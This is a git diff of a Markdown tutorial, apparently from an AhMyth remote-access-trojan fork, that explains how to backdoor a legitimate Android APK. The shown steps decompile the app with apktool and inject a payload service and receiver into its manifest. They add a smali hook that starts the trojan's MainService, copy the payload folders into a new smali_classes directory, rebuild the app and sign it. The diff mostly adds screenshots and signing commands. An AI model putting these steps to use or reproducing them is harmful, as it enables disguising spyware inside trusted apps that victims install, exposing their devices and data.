@@ -54,17 +54,22 @@ java -jar apktool.jar d original.apk
 <br></br>
 <details>
   <summary>ℹ️ Help</summary>
-
-- Original Manifest Before Injection
-Picture here
 <br></br>
 
-- Original Manifest After Injection
-Picture here
+> Before
+
+<img width="960" alt="Permissions Injection - BEFORE" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/86ae71ea-5c08-421b-9c1d-855002573f77">
+
+<br></br>
+
+> After
+
+<img width="960" alt="Permissions Injection - AFTER" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/6a2db259-6cc7-4f95-acae-f250fa94823a">
+
 </details>
 
 #
-04. Copy the payload *Service* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag, then save the file. Follow the dropdown *"Help"* example for further help.
+04. Copy the payload *Service* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag (Highlighted in Blue), then save the file. Follow the dropdown *"Help"* example for further help.
 ```xml
 <service android:enabled="true" android:exported="false" android:name="ahmyth.mine.king.ahmyth.MainService"/>
 ```
@@ -75,27 +80,35 @@ Picture here
 If the manifest contains existing services, then insert the payload service below the last service in the manifest like so:
 <br></br>
 
-- Before
+> Before
+
 - [Picture Here]()
+
 <br></br>
 
-- After
-- [Picture Here]()
-<br></br>
+> After
 
+- [Picture Here]()
+
+<br></br>
+#
 If the manifest does not contain any existing services, then insert the payload service just before the closing application tag in the manifest like so:
 <br></br>
 
-- Before
-- [Picture Here]()
+> Before
+
+<img width="960" alt="Service Injection - before" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/6f2ae2f7-bdf2-46b4-8608-a7f38620d970">
+
 <br></br>
 
-- After
-- [Picture Here]()
+> After
+
+<img width="960" alt="Service Injection - after" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/ee04bce3-413d-40a7-bbe9-d12f38315215">
+
 </details>
 
 #
-05. Copy the payload *Receiver* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it before the closing `</application>` tag, then save the file. Follow the dropdown *"Help"* example for further help.
+05. Copy the payload *Receiver* below, and inject it with the applications existing services, if there are no existing services in the original application's manifest then inject it both before the closing `</application>` tag (Highlighted in blue) but after the previously injected AhMyth Service (Highlighted in Green), then save the file. Follow the dropdown *"Help"* example for further help.
 ```xml
 <receiver android:enabled="true" android:exported="true" android:name="ahmyth.mine.king.ahmyth.MyReceiver">
     <intent-filter>
@@ -110,24 +123,31 @@ If the manifest does not contain any existing services, then insert the payload 
 If the manifest contains existing receivers, then insert the payload receiver below the last receiver in the manifest like so:
 <br></br>
 
-- Before
+> Before
+
 - [Picture Here]()
+
 <br></br>
 
-- After
-- [Picture Here]()
-<br></br>
+> After
 
+- [Picture Here]()
+
+<br></br>
+#
 If the manifest does not contain any existing receivers, then insert the payload receiver just before the closing application tag in the manifest like so:
 <br></br>
 
-- Before
-- [Picture Here]()
+> Before
+
+<img width="960" alt="Receiver Injection - Before" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/70c94c9d-4998-457e-b9ed-e7afbc3ea984">
+
 <br></br>
 
-- After
-- [Picture Here]()
-<br></br>
+> After
+
+<img width="960" alt="Receiver Injection - After" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/25603a09-4fc0-4729-afa5-f0c3d098947c">
+
 </details>
 
 #
@@ -164,8 +184,6 @@ If the manifest does not contain any existing receivers, then insert the payload
 
 </details>
 
-
-
 #
 07. After you have extracted the name of a suitable Main Class from the manifest, you'll want to go ahead and open *PowerShell* if you're on Windows, or the *Terminal* if you're on Linux or macOS, and paste the appropriate command in order to quickly locate the correct *"*.Smali"* file we need to inject our hook into, make sure to replace `path/to/original` with the path to the original APK you are backdooring, and `Class-Name-Here.smali` with the application's main class name you extracted from the manifest.
 - Windows
@@ -187,9 +205,11 @@ cd path/to/original; find -name "Class-Name-Here.smali"
 <summary>Injecting the Payload Hook</summary>
 <br></br>
 
-- 01. Locate the *1st* occurrence of the string `return-void`;
+- 01. Locate the *1st* occurrence of the string `return-void` (Highlighted in Blue);
 <br></br>
-- ['First "return-void" located' Picture Here]()
+
+<img width="408" alt="Hook Point" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/acf3d046-5fd1-40b3-923c-02e4caddc9bd">
+
 <br></br>
 
 - 02. Copy the new *Static Payload Hook* below.
@@ -198,9 +218,12 @@ cd path/to/original; find -name "Class-Name-Here.smali"
 invoke-static {}, Lahmyth/mine/king/AhMyth/MainService;->start()V
 ```
 <br></br>
-- 03. Inject the new *Static Payload Hook* just before the *1st* occurrence of the string `return-void`, then save the file.
+
+- 03. Inject the new *Static Payload Hook* (Highlighted in Red) just before the *1st* occurrence of the string `return-void` (Highlighted in Blue), then save the file.
 <br></br>
-- ['Payload hook Inserted Before "return-void"' Picture Here]()
+
+<img width="384" alt="Hook Injection" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/b9e73548-2d19-48bd-a00e-9e19af09847f">
+
 </details>
 
 #
@@ -218,27 +241,35 @@ invoke-static {}, Lahmyth/mine/king/AhMyth/MainService;->start()V
 
 Creating *smali_classes(X)* directories isn't as hard as it sounds.
 
-If the decompiled original application contains only one smali directory, then this directory will always be titled `"smali"`, in which case all we need to do is create a new `"smali_classes2"` directory and paste our copied AhMyth payload folders in the newly created `"smali_classes2"` directory
+If the decompiled original application contains only one smali directory, then this directory will always be titled `"smali"`, in which case all we need to do is create a new `"smali_classes2"` directory and paste our copied AhMyth payload folders in the newly created `"smali_classes2"` directory.
 <br></br>
 
-- Before
-- [Picture here]()
+> Before
+
+<img width="780" alt="before" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/e40ede71-5cf5-48ef-9f8d-f1bad729be6a">
+
 <br></br>
 
-- After
-- [Picture here]()
+> After
+
+<img width="780" alt="after" src="https://github.com/Morsmalleo/AhMyth/assets/64344168/47269eab-7a4a-44aa-93ec-5984477425a2">
+
+<br></br>
+#
 <br></br>
 
 If the decompiled original application contains multiple smali directories, then that means that we have a list of *smali_classes(X)* folders on our hands, you'll notice these directories are numbered as well. 
 
 So in order to create our new payload directory, all we need to do is following the numbering of the directories, which simply means that we create a *smali_classes(X)* folder based on the numbering of the last existing *smali_classes(X)* folder, so for example if this last existing *smali_classes(X)* folder is numbered as `smali_classes10`, then we simply create the directory `smali_classes11` and so on, the new directory's numbering should always be 1 more than the last existing *smali_classes(X)* folder.
 
-- Before
-- [Picture here]()
+> Before
+
+- [Insert Picture Here]()
 <br></br>
 
-- After
-- [Picture here]()
+> After
+
+- [Insert Picture Here]()
 <br></br>
 
 </details>
@@ -262,4 +293,10 @@ java -jar apktool.jar b original -o Ahmyth.apk
 ```
 
 #
-17. Sign the Backdoored application using an APK signer such as [Uber APK Signer](https://GitHub.com/patrickfav/uber-apk-signer)
+17. Sign the backdoored application using an APK signer. We recommend [Uber APK Signer](https://GitHub.com/patrickfav/uber-apk-signer) as it not only signs the payload, but also takes care of zipaligning the payload before signing it as well.
+```
+java -jar sign.jar -a path/to/Ahmyth.apk -o ~/path/to/output/folder
+```
+```
+java -jar sign.jar -a path/to/folder/containing/the/payload
+```
